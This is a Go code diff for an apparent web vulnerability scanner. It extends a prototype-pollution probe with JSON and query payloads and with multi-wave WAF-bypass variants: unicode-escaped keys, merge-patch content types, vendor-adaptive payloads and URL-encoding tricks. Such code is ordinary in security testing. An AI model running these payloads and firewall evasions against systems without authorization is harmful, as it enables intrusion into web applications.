@@ -14,6 +14,7 @@ import (
 	"strings"
 	"time"
 
+	"github.com/Autumn-27/artex/payload"
 	"golang.org/x/net/http2"
 	"golang.org/x/net/http2/hpack"
 	"golang.org/x/net/proxy"
@@ -258,37 +259,48 @@ func RunPrototypePollution(ctx context.Context, client *http.Client, targetURL, 
 	}{
 		{
 			"query_proto_bracket",
-			TargetSpec{Method: http.MethodGet, ParamIn: "query", Headers: spec.Headers, RawQueryPreserve: true},
+			deriveSpec(spec, func(s *TargetSpec) { s.Method = http.MethodGet; s.ParamIn = "query"; s.RawQueryPreserve = true }),
 			"__proto__[artexPp" + token + "]",
 			"polluted_" + token,
 		},
 		{
 			"query_constructor_proto",
-			TargetSpec{Method: http.MethodGet, ParamIn: "query", Headers: spec.Headers, RawQueryPreserve: true},
+			deriveSpec(spec, func(s *TargetSpec) { s.Method = http.MethodGet; s.ParamIn = "query"; s.RawQueryPreserve = true }),
 			"constructor[prototype][artexPp" + token + "]",
 			"polluted_" + token,
 		},
 		{
 			"query_encoded_proto",
-			TargetSpec{Method: http.MethodGet, ParamIn: "query", Headers: spec.Headers, RawQueryPreserve: true},
+			deriveSpec(spec, func(s *TargetSpec) { s.Method = http.MethodGet; s.ParamIn = "query"; s.RawQueryPreserve = true }),
 			"%5f%5fproto%5f%5f%5BartexPp" + token + "%5D",
 			"polluted_" + token,
 		},
 		{
 			"json_proto_merge",
-			TargetSpec{Method: http.MethodPost, ParamIn: "json", Headers: spec.Headers, BaseBody: spec.BaseBody},
+			deriveSpec(spec, func(s *TargetSpec) { s.Method = http.MethodPost; s.ParamIn = "json" }),
 			"__proto__.artexPp" + token,
 			"polluted_" + token,
 		},
 		{
 			"json_constructor_proto_merge",
-			TargetSpec{Method: http.MethodPost, ParamIn: "json", Headers: spec.Headers, BaseBody: spec.BaseBody},
+			deriveSpec(spec, func(s *TargetSpec) { s.Method = http.MethodPost; s.ParamIn = "json" }),
 			"constructor.prototype.artexPp" + token,
 			"polluted_" + token,
 		},
 	}
-	if spec.ParamIn != "" {
-		candidates[0].spec.Headers = spec.Headers
+	checkHit := func(status int, body string) bool {
+		if strings.Contains(body, `"artexPp`+token+`"`) && strings.Contains(body, `"polluted_`+token+`"`) &&
+			!strings.Contains(body, "__proto__") && !strings.Contains(body, "constructor") {
+			return true
+		}
+		if status >= 200 && status < 300 {
+			if _, body2, _, _, err2 := baselineForSpec(ctx, client, targetURL, deriveSpec(spec, func(s *TargetSpec) { s.Method = http.MethodGet; s.ParamIn = "query" })); err2 == nil {
+				if strings.Contains(body2, "polluted_"+token) && strings.Contains(body2, "artexPp"+token) {
+					return true
+				}
+			}
+		}
+		return false
 	}
 	wafBlocked := false
 	rateLimited := false
@@ -303,17 +315,7 @@ func RunPrototypePollution(ctx context.Context, client *http.Client, targetURL, 
 		if isWAFBlockStatus(status) {
 			wafBlocked = true
 		}
-		// Genuine signal if merged JSON key/value appears WITHOUT raw __proto__/constructor echo,
-		// or a repeated clean GET leaks the polluted value.
-		hit := strings.Contains(body, `"artexPp`+token+`"`) && strings.Contains(body, `"polluted_`+token+`"`) &&
-			!strings.Contains(body, "__proto__") && !strings.Contains(body, "constructor")
-		if !hit && status >= 200 && status < 300 {
-			if _, body2, _, _, err2 := baselineForSpec(ctx, client, targetURL, TargetSpec{Method: http.MethodGet, Headers: spec.Headers}); err2 == nil {
-				if strings.Contains(body2, "polluted_"+token) && strings.Contains(body2, "artexPp"+token) {
-					hit = true
-				}
-			}
-		}
+		hit := checkHit(status, body)
 		probes = append(probes, ProbeResult{
 			Name:     c.name,
 			Injected: c.pName + "=" + c.val,
@@ -325,22 +327,120 @@ func RunPrototypePollution(ctx context.Context, client *http.Client, targetURL, 
 		}
 	}
 	if wafBlocked {
-		encBody := `{"__proto__": {"artexPp` + token + `": "polluted_` + token + `"}}`
-		st, body, _, _, err := doSpecProbe(ctx, client, targetURL, "json", encBody, TargetSpec{
-			Method: http.MethodPost, ParamIn: "json", Headers: withBypassHeaders(spec, map[string]string{"Content-Type": "application/merge-patch+json"}).Headers, BaseBody: encBody,
-		})
-		if err == nil {
-			if st == http.StatusTooManyRequests {
-				rateLimited = true
+		wafWaves := maxWaveCount(spec.AdaptiveWAFWaves, 1)
+		seenPP := map[string]bool{}
+		jsonVariants := []struct {
+			ct   string
+			body string
+			name string
+		}{
+			{"application/merge-patch+json", `{"__proto__": {"artexPp` + token + `": "polluted_` + token + `"}}`, "proto_merge_patch_waf_bypass"},
+			{"application/json", `{"\u005f\u005fproto\u005f\u005f":{"artexPp` + token + `":"polluted_` + token + `"}}`, "proto_json_unicode_key_bypass"},
+			{"application/json", `{"constructor":{"prototype":{"artexPp` + token + `":"polluted_` + token + `"}}}`, "proto_json_constructor_bypass"},
+		}
+		for wave := 0; wave < wafWaves; wave++ {
+			if wave < len(jsonVariants) {
+				jv := jsonVariants[wave]
+				if !seenPP[jv.name] {
+					seenPP[jv.name] = true
+					jSpec := deriveSpec(spec, func(s *TargetSpec) {
+						s.Method = http.MethodPost
+						s.ParamIn = "header"
+						s.BaseBody = jv.body
+						if s.Headers == nil {
+							s.Headers = map[string]string{}
+						}
+						s.Headers["Content-Type"] = jv.ct
+					})
+					st, body, _, _, err := doSpecProbe(ctx, client, targetURL, "", "", jSpec)
+					if err == nil {
+						if st == http.StatusTooManyRequests {
+							rateLimited = true
+						}
+						hit := checkHit(st, body)
+						probes = append(probes, ProbeResult{
+							Name: jv.name, Injected: jv.body, Hit: hit,
+							Detail: verdictText(hit, "JSON 原型链污染绕过 WAF 命中", "WAF 变体未命中"),
+						})
+						if hit {
+							return finalizeResultFlags(joinProbes("prototype_pollution", token, probes, "WAF bypass prototype pollution verified"), wafBlocked, rateLimited)
+						}
+					}
+				}
 			}
-			hit := strings.Contains(body, `"artexPp`+token+`"`) && strings.Contains(body, `"polluted_`+token+`"`) &&
-				!strings.Contains(body, "__proto__") && !strings.Contains(body, "constructor")
-			probes = append(probes, ProbeResult{
-				Name: "proto_merge_patch_waf_bypass", Injected: encBody, Hit: hit,
-				Detail: verdictText(hit, "merge-patch+json 绕过 WAF 触发原型链污染", "WAF 变体未命中"),
-			})
-			if hit {
-				return finalizeResultFlags(joinProbes("prototype_pollution", token, probes, "WAF bypass prototype pollution verified"), wafBlocked, rateLimited)
+			vendor := wafVendorOrGeneric(spec.WAFVendor)
+			if wave >= 3 && vendor != "generic" {
+				vendor = "generic"
+			}
+			for _, cand := range payload.SynthesizeAdaptivePayloads(payload.AdaptiveSpec{
+				VulnClass: "prototype_pollution",
+				WAFVendor: vendor,
+				Nonce:     token,
+			}) {
+				if cand.Payload == "" {
+					continue
+				}
+				if cand.Context == "json" {
+					key := "json:" + cand.Payload
+					if seenPP[key] {
+						continue
+					}
+					seenPP[key] = true
+					jSpec := deriveSpec(spec, func(s *TargetSpec) {
+						s.Method = http.MethodPost
+						s.ParamIn = "header"
+						s.BaseBody = cand.Payload
+						if s.Headers == nil {
+							s.Headers = map[string]string{}
+						}
+						s.Headers["Content-Type"] = "application/merge-patch+json"
+					})
+					st, body, _, _, err := doSpecProbe(ctx, client, targetURL, "", "", jSpec)
+					if err == nil {
+						if st == http.StatusTooManyRequests {
+							rateLimited = true
+						}
+						hit := checkHit(st, body)
+						probes = append(probes, ProbeResult{
+							Name: "pp_adaptive_json_" + cand.Technique, Injected: cand.Payload, Hit: hit,
+							Detail: verdictText(hit, "自适应 JSON 原型链绕过命中", "WAF 变体未命中"),
+						})
+						if hit {
+							return finalizeResultFlags(joinProbes("prototype_pollution", token, probes, "adaptive WAF bypass prototype pollution verified"), wafBlocked, rateLimited)
+						}
+					}
+					continue
+				}
+				// Query-context candidates: transform safely on query string without JSON corruption.
+				qEncs := []string{"", "double_url", "url_case_mix"}
+				qVal := cand.Payload
+				if enc := qEncs[wave%len(qEncs)]; enc != "" {
+					if tp := payload.TransformWebPayload(qVal, enc); tp != "" {
+						qVal = tp
+					}
+				}
+				if k, v, ok := strings.Cut(qVal, "="); ok && !seenPP["query:"+qVal] {
+					seenPP["query:"+qVal] = true
+					qSpec := deriveSpec(spec, func(s *TargetSpec) {
+						s.Method = http.MethodGet
+						s.ParamIn = "query"
+						s.RawQueryPreserve = true
+					})
+					st, body, _, _, err := doSpecProbe(ctx, client, targetURL, k, v, qSpec)
+					if err == nil {
+						if st == http.StatusTooManyRequests {
+							rateLimited = true
+						}
+						hit := checkHit(st, body)
+						probes = append(probes, ProbeResult{
+							Name: "pp_adaptive_query_" + cand.Technique, Injected: qVal, Hit: hit,
+							Detail: verdictText(hit, "自适应 Query 原型链绕过命中", "WAF 变体未命中"),
+						})
+						if hit {
+							return finalizeResultFlags(joinProbes("prototype_pollution", token, probes, "adaptive query prototype pollution verified"), wafBlocked, rateLimited)
+						}
+					}
+				}
 			}
 		}
 	}
